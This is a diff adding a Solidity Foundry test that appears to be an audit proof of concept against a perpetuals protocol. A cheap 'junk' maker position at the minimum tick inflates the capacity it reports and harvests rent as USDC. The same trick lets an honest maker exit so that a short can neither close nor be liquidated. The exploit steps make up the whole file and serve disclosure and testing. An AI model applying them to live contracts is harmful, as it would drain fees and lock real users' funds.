@@ -1,0 +1,147 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../Base.sol";
+import {Perp} from "../../src/Perp.sol";
+import {PoolId} from "@uniswap/v4-core/src/types/PoolId.sol";
+import {IBeacon} from "@strobe/beacons/src/interfaces/IBeacon.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import "../../src/libraries/Structs.sol";
+import "../../src/libraries/Constants.sol";
+
+contract JunkCapPoC is Base {
+    Perp internal perp;
+    PoolId internal poolId;
+
+    address internal ATTACKER = makeAddr("attacker");
+    address internal SHORT = makeAddr("shortTaker");
+
+    int24 internal constant JUNK_LOWER = MIN_TICK; // -138180
+    int24 internal constant JUNK_UPPER = MIN_TICK + TICK_SPACING; // -138150
+    uint128 internal constant JUNK_LIQUIDITY = 3_300_000_000_000; // ~4.95 USDC of amount1
+
+    function setUp() public override {
+        super.setUp();
+        (, perp, poolId) = deployBeaconAndPerp();
+    }
+
+    function test_junkCapacity() public {
+        // honest maker: 200 USDC, wide range around $50
+        uint256 honest = openMaker(perp);
+        Capacity memory capHonest = perp.capacity();
+        Maker memory mHonest = makerDetails(perp, honest);
+        emit log_named_uint("honest margin (USDC 6dp)", MAKER_MARGIN);
+        emit log_named_uint("honest cap.short (perp 6dp)", capHonest.short);
+        emit log_named_uint("honest cap.long  (perp 6dp)", capHonest.long);
+
+        // attacker: 5 USDC at [MIN_TICK, MIN_TICK+30]
+        uint256 junk = openMaker(perp, ATTACKER, ATTACKER, MIN_OPENING_MARGIN, JUNK_LIQUIDITY, JUNK_LOWER, JUNK_UPPER);
+        Capacity memory capAfter = perp.capacity();
+        Maker memory mJunk = makerDetails(perp, junk);
+        Position memory pJunk = position(perp, junk);
+
+        emit log_named_uint("junk margin (USDC 6dp)", MIN_OPENING_MARGIN);
+        emit log_named_int("junk delta.amount0 (perps owed)", pJunk.delta.amount0());
+        emit log_named_int("junk delta.amount1 (usd owed)", pJunk.delta.amount1());
+        emit log_named_uint("junk cap.short (perp 6dp)", mJunk.capacity.short);
+        emit log_named_uint("junk cap.long  (perp 6dp)", mJunk.capacity.long);
+        emit log_named_uint("total cap.short after", capAfter.short);
+        emit log_named_uint("junk share of cap.short (ppm)", uint256(mJunk.capacity.short) * 1e6 / capAfter.short);
+        emit log_named_uint("junk notional @ $50 (USDC 6dp)", uint256(mJunk.capacity.short) * 50);
+
+        assertGt(mJunk.capacity.short, capHonest.short * 1000, "junk cap not >>1000x honest cap");
+
+        // ---- a short taker opens against the honest maker's real liquidity ----
+        uint256 shortId = openTaker(perp, SHORT, SHORT, 20e6, -0.4e6);
+        OpenInterest memory oi = perp.openInterest();
+        emit log_named_uint("oi.short after taker", oi.short);
+
+        // ---- 1 day of utilisation rent ----
+        vm.warp(block.timestamp + 1 days);
+
+        // poke both makers with a no-op adjust to realise accrued fees into margin
+        uint128 honestMarginBefore = position(perp, honest).margin;
+        uint128 junkMarginBefore = position(perp, junk).margin;
+
+        vm.prank(MAKER_HOLDER);
+        perp.adjustMaker(
+            AdjustMakerParams({
+                posId: honest, liquidityDelta: 0, marginDelta: 0, amt0Limit: 0, amt1Limit: 0
+            })
+        );
+        vm.prank(ATTACKER);
+        perp.adjustMaker(
+            AdjustMakerParams({posId: junk, liquidityDelta: 0, marginDelta: 0, amt0Limit: 0, amt1Limit: 0})
+        );
+
+        emit log_named_int(
+            "honest margin delta after 1d", int256(uint256(position(perp, honest).margin)) - int256(uint256(honestMarginBefore))
+        );
+        emit log_named_int(
+            "junk   margin delta after 1d", int256(uint256(position(perp, junk).margin)) - int256(uint256(junkMarginBefore))
+        );
+        emit log_named_uint("short taker margin", position(perp, shortId).margin);
+
+        // ---- attacker harvests the rent as real USDC without closing the position ----
+        uint128 junkMargin = position(perp, junk).margin;
+        int128 harvest = int128(junkMargin) - int128(MIN_OPENING_MARGIN);
+        uint256 usdcBefore = usdc.balanceOf(ATTACKER);
+        vm.prank(ATTACKER);
+        perp.adjustMaker(
+            AdjustMakerParams({posId: junk, liquidityDelta: 0, marginDelta: -harvest, amt0Limit: 0, amt1Limit: 0})
+        );
+        emit log_named_uint("attacker USDC harvested", usdc.balanceOf(ATTACKER) - usdcBefore);
+        emit log_named_uint("junk margin left", position(perp, junk).margin);
+        emit log_named_uint("junk cap.short still", makerDetails(perp, junk).capacity.short);
+    }
+
+    function test_junkCapLetsHonestMakerStrandShorts() public {
+        uint256 honest = openMaker(perp);
+        uint256 shortId = openTaker(perp, SHORT, SHORT, 20e6, -0.4e6);
+
+        // WITHOUT junk capacity: sole honest maker cannot fully withdraw
+        uint128 liq = makerDetails(perp, honest).liquidity;
+        vm.prank(MAKER_HOLDER);
+        vm.expectRevert();
+        perp.adjustMaker(
+            AdjustMakerParams({
+                posId: honest,
+                liquidityDelta: -int128(liq),
+                marginDelta: 0,
+                amt0Limit: 0,
+                amt1Limit: 0
+            })
+        );
+
+        // attacker posts $5 of junk SHORT capacity ...
+        openMaker(perp, ATTACKER, ATTACKER, MIN_OPENING_MARGIN, JUNK_LIQUIDITY, JUNK_LOWER, JUNK_UPPER);
+        // ... plus LONG capacity so the exiting maker's converted long OI fits (this part is NOT free)
+        openMaker(perp, ATTACKER, ATTACKER, 800e6, 2e7, 41010, 60000);
+        emit log_named_uint("cap.long after attacker long maker", perp.capacity().long);
+
+        // NOW the honest maker can fully withdraw
+        vm.prank(MAKER_HOLDER);
+        perp.adjustMaker(
+            AdjustMakerParams({
+                posId: honest,
+                liquidityDelta: -int128(liq),
+                marginDelta: 0,
+                amt0Limit: 0,
+                amt1Limit: 0
+            })
+        );
+        emit log_named_uint("cap.short after honest exit", perp.capacity().short);
+        emit log_named_uint("oi.short after honest exit", perp.openInterest().short);
+
+        // the short can no longer close
+        vm.prank(SHORT);
+        vm.expectRevert();
+        perp.adjustTaker(
+            AdjustTakerParams({posId: shortId, perpDelta: 0.4e6, marginDelta: 0, amt1Limit: type(uint128).max})
+        );
+
+        // and cannot be liquidated
+        vm.expectRevert();
+        perp.liquidateTaker(shortId, address(this), 0.4e6);
+    }
+}
